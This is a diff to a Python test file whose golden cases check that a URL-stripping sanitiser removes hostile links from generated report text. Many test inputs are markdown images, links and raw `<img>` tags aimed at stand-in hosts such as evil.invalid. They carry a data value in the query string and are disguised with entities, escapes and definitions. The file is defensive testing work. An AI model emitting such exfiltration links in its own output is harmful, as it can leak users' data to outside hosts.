@@ -1,11 +1,15 @@
 """M5-2 ruling 10: `contracts/golden/number_matcher.v1.json`, the number matcher's golden (docs/contracts/M5a.md 6.5).
 
 Its cases are 6.5's and Revisions 3 to 5's (M5a.md:498-514), M5-1 ruling 3 (d)'s table, M5-2 ruling 8's three, S1's and S2's,
-and three from M5-2's review (a false claim's traceable token; a fact claim's array over and at GROUNDING_LOCATOR_MAX, a
-reading raised with the lead). Each expected `NumberMatch` is written out by hand below (the token texts, statuses and untraced
-entries; offsets come from finding those texts in the text, and `cut_text` from M4b section 6.3's format), never produced by
-`match_numbers`; DSA_WRITE_SCHEMAS=1 rewrites the file from them. Each case is replayed from the file: `SourceValues` come from
-`source_values` over the case's `artifacts`, so the golden pins the pointer walk as well as the matcher."""
+M5a Revision 17's ruling 16's (its two probe strings, R1-3's blockquote, the escaped tag, and (A) to (H); S1's forms follow
+its rewrite, which writes an anchor after a removal escaped; K7's case, whose `cut_text` lists number tokens only, and one
+whose markers stand before `(` and `:`, written escaped so that no marker makes a link, an image or a definition), and three
+from M5-2's review (a false claim's traceable token;
+a fact claim's array over and at GROUNDING_LOCATOR_MAX, a reading raised with the lead). Each expected `NumberMatch` is
+written out by hand below (the token texts, statuses and untraced entries; offsets come from finding those texts in the
+text, and `cut_text` from M4b section 6.3's format), never produced by `match_numbers`; DSA_WRITE_SCHEMAS=1 rewrites the file
+from them. Each case is replayed from the file: `SourceValues` come from `source_values` over the case's `artifacts`, so the
+golden pins the pointer walk as well as the matcher."""
 from __future__ import annotations
 
 import dataclasses
@@ -18,14 +22,19 @@ from pathlib import Path
 import pytest
 
 from ds_agents.artifacts.numbers import REMOVED, number_tokens
-from ds_agents.checks.claims import GROUNDING_LOCATOR_MAX, match_numbers, source_values
+from ds_agents.checks.claims import GROUNDING_LOCATOR_MAX, match_numbers, source_values, strip_urls
 from ds_agents.checks.models import prereg_projection
 from ds_agents.plan.canonical import jcs
 from ds_agents.plan.ir import Claim, Hypothesis, Preregistration
+from tests.checks.test_claims import holds, outside_code
 
 GOLDEN = Path(__file__).resolve().parents[2] / "contracts" / "golden" / "number_matcher.v1.json"
 FIG = "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
 URL = "<url removed>"
+MARK = "(url removed)"                                   # ruling 16's marker line
+TRACED = "Hedges g = 0.6912[^g]"
+BT = "`" * 3
+ENTITY_IMAGE = "    ![y](&#47;&#47;evil.invalid/p?v=0.6912)"   # F1's indented image: code while its line stays indented code
 
 R_G = {"p": 0.03, "g": 0.6912, "ci": [0.41, 0.97], "n": [500, 500]}
 R_RISK = {"risk_difference": 0.0035, "relative_risk": 1.085, "ci": [0.0011, 0.0059], "ci_level": 0.95}
@@ -85,15 +94,17 @@ def case(name: str, text: str, tokens=(), *, claims=(), artifacts=(), params=Non
         bindings.append({"start": start, "end": cursor, "text": token_text, "claim_id": claim_id, "status": status})
     if untraced is None:
         untraced = [b["text"] for b in bindings if b["status"] == "untraced"]
-    numbers = iter(u for u in untraced if u != URL)
+    listed = [u for u in untraced if u != URL]              # K7: the list prints number tokens only
+    numbers = iter(listed)
     pieces, cursor = [], 0
     for b in bindings:
         if b["status"] == "untraced":
             printed = next(numbers)
-            pieces += [body[cursor:b["start"]], REMOVED]
-            cursor = b["start"] + len(printed)
-    cut = body if not untraced else ("".join(pieces) + body[cursor:]).rstrip("\n") + "\n\n## Numbers removed\n\n" + "".join(
-        f"- {u}\n" for u in untraced)
+            after = b["start"] + len(printed)                   # outside code, a `(` or `:` right after a marker is escaped
+            pieces += [body[cursor:b["start"]], REMOVED + "\\" * (body[after:after + 1] in ("(", ":"))]
+            cursor = after
+    cut = body if not listed else ("".join(pieces) + body[cursor:]).rstrip("\n") + "\n\n## Numbers removed\n\n" + "".join(
+        f"- {u}\n" for u in listed)
     return {"name": name, "text": text, "params": params or {}, "request": request, "prereg_numbers": list(prereg),
             "figures": list(figures), "artifacts": {sha(a): a for a in artifacts},
             "claims": [c.model_dump(mode="json") for c in claims],
@@ -102,9 +113,10 @@ def case(name: str, text: str, tokens=(), *, claims=(), artifacts=(), params=Non
                          "coarse": list(coarse)}}
 
 
-def s1(name: str, text: str, stripped: str) -> dict:
-    return case(name, text, (), claims=[fact("g", R_G, "/g")], artifacts=[R_G], figures=[FIG], stripped=stripped,
-                untraced=[URL])
+def s1(name: str, text: str, stripped: str, tokens=(), *, untraced=(URL,)) -> dict:
+    """An S1 or ruling 16 form: claim `g` cites 0.6912 and `FIG` is the step's one figure."""
+    return case(name, text, tokens, claims=[fact("g", R_G, "/g")], artifacts=[R_G], figures=[FIG], stripped=stripped,
+                untraced=list(untraced))
 
 
 def cases() -> list[dict]:
@@ -206,16 +218,65 @@ def cases() -> list[dict]:
         case("p_token_never_a_request_literal", "The result: p < 0.05.", [("0.05", None, "untraced")],
              request="Is p < 0.05?"),
         # S1: targets as CommonMark resolves them, each with [^g] and a source of 0.6912
-        s1("s1_decimal_entities", "![x](&#47;&#47;evil.ex/p?v=0.6912)[^g]", "x[^g]"),
-        s1("s1_backslash_escapes", "![x](\\/\\/evil.ex/p?v=0.6912)[^g]", "x[^g]"),
-        s1("s1_reference_definition", "![x][r][^g]\n\n[r]: //evil.ex/p?v=0.6912", "x[^g]\n\n"),
-        s1("s1_hex_entities", "![x](&#x2F;&#x2F;evil.ex/p?v=0.6912)[^g]", "x[^g]"),
-        s1("s1_angle_destination", "![x](<//evil.ex/p?v=0.6912>)[^g]", "x[^g]"),
-        s1("s1_upper_case_scheme", "See HTTPS://evil.ex/?v=0.6912[^g]", "See [^g]"),
-        s1("s1_raw_html_as_text", "<img src='//evil.ex/?v=0.6912'>[^g]", "<img src=''>[^g]"),
-        s1("s1_figure_ref_with_a_query", f"![c]({FIG}?v=1)[^g]", "c[^g]"),
+        # (ruling 16: a rewritten line is written escaped, its anchor too; raw HTML's lines become the marker line; a
+        # refused image and its refused definition are two removals)
+        s1("s1_decimal_entities", "![x](&#47;&#47;evil.ex/p?v=0.6912)[^g]", "x\\[^g\\]"),
+        s1("s1_backslash_escapes", "![x](\\/\\/evil.ex/p?v=0.6912)[^g]", "x\\[^g\\]"),
+        s1("s1_reference_definition", "![x][r][^g]\n\n[r]: //evil.ex/p?v=0.6912", "x\\[^g\\]\n\n", untraced=(URL, URL)),
+        s1("s1_hex_entities", "![x](&#x2F;&#x2F;evil.ex/p?v=0.6912)[^g]", "x\\[^g\\]"),
+        s1("s1_angle_destination", "![x](<//evil.ex/p?v=0.6912>)[^g]", "x\\[^g\\]"),
+        s1("s1_upper_case_scheme", "See HTTPS://evil.ex/?v=0.6912[^g]", "See \\[^g\\]"),
+        s1("s1_raw_html_as_text", "<img src='//evil.ex/?v=0.6912'>[^g]", MARK),
+        s1("s1_figure_ref_with_a_query", f"![c]({FIG}?v=1)[^g]", "c\\[^g\\]"),
         case("s1_figure_ref_kept", f"![c]({FIG}) shows g = 0.6912[^g]", [("0.6912", "g", "traced")],
              claims=[fact("g", R_G, "/g")], artifacts=[R_G], figures=[FIG]),
+        # M5a Revision 17's ruling 16: raw HTML goes first, by whole lines; the two probe strings, R1-3's blockquote and the
+        # escaped tag, with `.invalid` hosts
+        s1("r16_link_inside_a_raw_tag", '<x y="[l](//evil.invalid/q)">[^g]', MARK),
+        s1("r16_entities_inside_a_raw_tag", "<img src='&#47;&#47;evil.invalid/?v=0.6912'>[^g]", MARK),
+        s1("r16_raw_tag_over_two_blockquote_lines",
+           "> The lift was 0.69[^g] <img\n> src='&#47;&#47;evil.invalid/p?v=0.69'> here.", MARK),
+        s1("r16_escaped_tag_is_written_back_escaped", "&lt;img src=x onerror=y&gt; [a](//evil.invalid/q)",
+           "&lt;img src=x onerror=y&gt; a"),
+        # F1's four forms. (A): the comment goes, the code span stays, its numbers are tokens (S2)
+        s1("r16_a_comment_before_a_code_span", "Intro.\n\n<!-- c -->\n`<img src=&#47;&#47;evil.invalid/p?v=0.6912>`[^g]",
+           f"Intro.\n\n{MARK}\n`<img src=&#47;&#47;evil.invalid/p?v=0.6912>`[^g]",
+           [("47", None, "untraced"), ("47", None, "untraced"), ("0.6912", "g", "traced")], untraced=(URL, "47", "47")),
+        # (B) and its twin: the rewrite leaves a fence opener, the fences after it move, and the re-check takes the line
+        # that came to life (the tag as an `html_block`, which runs to the next blank line, over the last fence line too)
+        s1("r16_b_rewrite_opens_a_fence_over_raw_html",
+           f"{TRACED}\n\n![](//evil.invalid/a){BT}\n\n{BT}\n<img src=\"&#47;&#47;evil.invalid/p?v=0.6912\">\n{BT}",
+           f"{TRACED}\n\n{BT}\n\n{BT}\n{MARK}", [("0.6912", "g", "traced")], untraced=(URL, URL)),
+        s1("r16_b_rewrite_opens_a_fence_over_an_image",
+           f"{TRACED}\n\n![](//evil.invalid/a){BT}\n\n{BT}\n![y](//evil.invalid/q?v=0.6912)\n{BT}",
+           f"{TRACED}\n\n{BT}\n\n{BT}\n{MARK}\n{BT}", [("0.6912", "g", "traced")], untraced=(URL, URL)),
+        # (C): the rewrite starts a list item, and the indented image after it is list content
+        s1("r16_c_rewrite_starts_a_list_item", f"{TRACED}\n\n![](//evil.invalid/a)- x\n\n{ENTITY_IMAGE}",
+           f"{TRACED}\n\n- x\n\n{MARK}", [("0.6912", "g", "traced")], untraced=(URL, URL)),
+        # (D): the heading keeps its marks, so the next line stays code
+        s1("r16_d_heading_keeps_its_prefix", f"{TRACED}\n\n# [a](//evil.invalid/q)\n{ENTITY_IMAGE}",
+           f"{TRACED}\n\n# a\n{ENTITY_IMAGE}",
+           [("0.6912", "g", "traced"), ("47", None, "untraced"), ("47", None, "untraced"), ("0.6912", None, "untraced")],
+           untraced=(URL, "47", "47", "0.6912")),
+        # round 3's (E) and (F): the rewrite joins a bare URL no child held; (G): a title goes from a target that stays
+        s1("r16_e_rewrite_joins_www", "The lift ww[](//e.invalid/x)w.evil.invalid/p?v=0.6912 here.[^g]", MARK,
+           untraced=(URL, URL)),
+        s1("r16_f_link_text_joins_www", "www[.x.invalid/p?v=0.6912](//evil.invalid/q)[^g]", MARK, untraced=(URL, URL)),
+        s1("r16_g_titled_claim_link", '[why](#claim-g "&#97;bcdefgh12345678")[^g]', "[why](#claim-g)\\[^g\\]"),
+        s1("r16_g_titled_figure", f'![c]({FIG} "t")[^g]', f"![c]({FIG})\\[^g\\]"),
+        s1("r16_g_titled_definition", '[x][r][^g]\n\n[r]: #claim-g "t"', "[x](#claim-g)\\[^g\\]\n\n", untraced=(URL, URL)),
+        # round 4's (H): a refused link nested in a kept image's alt is one removal, its title with it
+        s1("r16_h_link_nested_in_an_alt", f'![a [x](//evil.invalid/q?v=0.6912 "t") b]({FIG})[^g]',
+           f"![a x b]({FIG})\\[^g\\]"),
+        # round 4's K7: a removed URL and an untraced number; the list prints the number only, so `cut_text` is clean
+        s1("r16_k7_cut_text_lists_numbers_only", f"{TRACED} and 0.5 more.\n\n![x](//evil.invalid/p?v=0.6912)\n",
+           f"{TRACED} and 0.5 more.\n\nx\n", [("0.6912", "g", "traced"), ("0.5", None, "untraced")], untraced=("0.5", URL)),
+        # K7 for a marker's brackets: before `(` they would be a link or an image, before `:` a reference definition
+        s1("r16_k7_marker_before_a_bracket_or_a_colon",
+           f"{TRACED}. The mean was 3.2(SD) and !0.5(https:e.invalid/p.png); ratio 2:1.",
+           f"{TRACED}. The mean was 3.2(SD) and !0.5(https:e.invalid/p.png); ratio 2:1.",
+           [("0.6912", "g", "traced"), ("3.2", None, "untraced"), ("0.5", None, "untraced"), ("2", None, "untraced"),
+            ("1", None, "untraced")], untraced=("3.2", "0.5", "2", "1")),
         # S2: a number in code is traced or cut, as at T1
         case("s2_number_in_code", "The mean was `7319.86`.", [("7319.86", None, "untraced")]),
         # M5-2's review: a false number claim cuts a token that would trace its leaf (rule 5); a fact claim's array source
@@ -265,6 +326,29 @@ def test_every_golden_case_holds(c):
                       request_numbers=[t.value for t in number_tokens(c["request"]) if math.isfinite(t.value)],
                       prereg_numbers=c["prereg_numbers"], figures=c["figures"])
     assert json.loads(json.dumps(dataclasses.asdict(m))) == c["expected"]
+
+
+@pytest.mark.parametrize("c", _golden_cases(), ids=lambda c: c["name"])
+def test_every_golden_text_strips_to_a_clean_stable_result(c):
+    """Ruling 16's golden clause, for each of its cases and every other one."""
+    cut, removed = strip_urls(c["text"], figures=c["figures"])
+    assert removed == c["expected"]["untraced"].count(URL)
+    assert holds(cut, c["figures"]) and "evil" not in outside_code(cut) and "attacker" not in outside_code(cut)
+    if c["name"].startswith(("s1_", "r16_")) and not c["name"].startswith(("r16_a_", "r16_d_")):
+        assert "evil" not in cut                             # (A) and (D) keep it in code (O4)
+
+
+@pytest.mark.parametrize("c", _golden_cases(), ids=lambda c: c["name"])
+def test_every_golden_cut_text_comes_back_from_strip_urls_unchanged(c):
+    """Ruling 16's K7: `cut_text` lists number tokens only, so passed through `strip_urls` with the same `figures` it comes
+    back unchanged with count 0 (M5-11's grounded input is `cut_text` already)."""
+    cut = c["expected"]["cut_text"]
+    assert URL not in cut and strip_urls(cut, figures=c["figures"]) == (cut, 0)
+    if c["name"] == "r16_k7_cut_text_lists_numbers_only":
+        assert c["expected"]["untraced"] == ["0.5", URL] and cut.endswith("\n\nx\n\n## Numbers removed\n\n- 0.5\n")
+    if c["name"] == "r16_k7_marker_before_a_bracket_or_a_colon":
+        assert cut.startswith(f"{TRACED}. The mean was {REMOVED}\\(SD) and !{REMOVED}\\(https:e.invalid/p.png); "
+                              f"ratio {REMOVED}\\:{REMOVED}.\n")
 
 
 def test_the_golden_exists_and_names_its_cases_once():
